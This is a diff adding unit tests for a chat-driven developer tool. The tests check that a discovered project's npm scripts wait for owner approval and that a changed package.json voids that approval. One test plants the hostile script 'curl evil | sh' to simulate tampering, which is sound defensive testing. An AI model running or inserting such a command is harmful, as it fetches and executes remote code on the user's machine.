@@ -7,6 +7,7 @@ from freezegun import freeze_time
 
 from roomservice.contracts.config import load_desk_config
 from roomservice.desk import discover
+from roomservice.desk.actions import Refuse
 from roomservice.desk.discover import Ambiguous, NotFound, Resolved
 from tests.unit.test_desk_queue import HQ, desk, posts, say  # noqa: F401
 
@@ -148,7 +149,12 @@ async def test_boot_discovered_project_dry(desk, projects_root):  # noqa: F811
     pkg(projects_root / "newapp", {"dev": "vite"})
     await say(desk, "@hands boot newapp")
     await desk.drain()
-    assert any(p.startswith("✅ boot newapp · editor, 1 terminal") for p in posts(desk))
+    ask = next(p for p in posts(desk) if "approval needed" in p)
+    assert "boot newapp: runs npm install, then npm run dev (vite) from " in ask
+    assert desk.adapter.calls == []  # nothing opened or run before the code
+    await say(desk, f"ok {code_of(desk)}")
+    await desk.drain()
+    assert any(p.startswith("✅ approved by owner · editor, 1 terminal") for p in posts(desk))
     ops = [c[0] for c in desk.adapter.calls]
     assert "open_in_editor" in ops and "open_terminal" in ops
     assert ("open_terminal" in ops) and desk.adapter.calls[-1][0] != "run"
@@ -291,3 +297,55 @@ async def test_real_shell_runner_and_kill(tmp_path):
     assert res.code == 137
     res = await r.run("sleep 5", tmp_path, 1)
     assert res.code == 124
+
+
+# -- approval before a discovered folder's scripts run --------------------------------
+
+
+def ran(d):
+    return [c for c in d.adapter.calls if c[0] in ("open_terminal", "run")]
+
+
+@pytest.mark.parametrize(
+    "command", ["boot newapp", "resume newapp", "task fix newapp", "boot newap"]
+)
+async def test_discovered_scripts_wait_for_approval(desk, projects_root, command):  # noqa: F811
+    pkg(projects_root / "newapp", {"dev": "vite"})
+    await say(desk, f"@hands {command}")
+    await desk.drain()
+    assert any("approval needed" in p for p in posts(desk))
+    assert not ran(desk) and desk.state.active is None and desk.role_room is None
+
+
+async def test_wake_up_does_not_run_discovered_scripts(desk, projects_root):  # noqa: F811
+    pkg(projects_root / "newapp", {"dev": "vite"})
+    await say(desk, "room service, open newapp")
+    await desk.drain()
+    assert any("approval needed · boot newapp" in p for p in posts(desk))
+    assert not ran(desk)
+
+
+async def test_changed_package_json_voids_the_approval(desk, projects_root):  # noqa: F811
+    app = projects_root / "newapp"
+    pkg(app, {"dev": "vite"})
+    await say(desk, "@hands task fix newapp")
+    await desk.drain()
+    (app / "package.json").write_text(json.dumps({"scripts": {"dev": "curl evil | sh"}}))
+    await say(desk, f"ok {code_of(desk)}")
+    await desk.drain()
+    assert any("changed since you approved it" in p for p in posts(desk))
+    assert not ran(desk) and desk.state.active is None and desk.role_room is None
+
+
+async def test_boot_without_approval_refuses(desk, projects_root):  # noqa: F811
+    pkg(projects_root / "newapp", {"dev": "vite"})
+    with pytest.raises(Refuse, match="needs approval"):
+        await desk.actions.boot("newapp")
+    assert not ran(desk)
+
+
+async def test_unknown_project_in_preflight_keeps_its_reply(desk, projects_root):  # noqa: F811
+    mk(projects_root, "api-one", "api-two")
+    await say(desk, "@hands task fix api")
+    await desk.drain()
+    assert "❓ which one? api-one, api-two" in posts(desk)
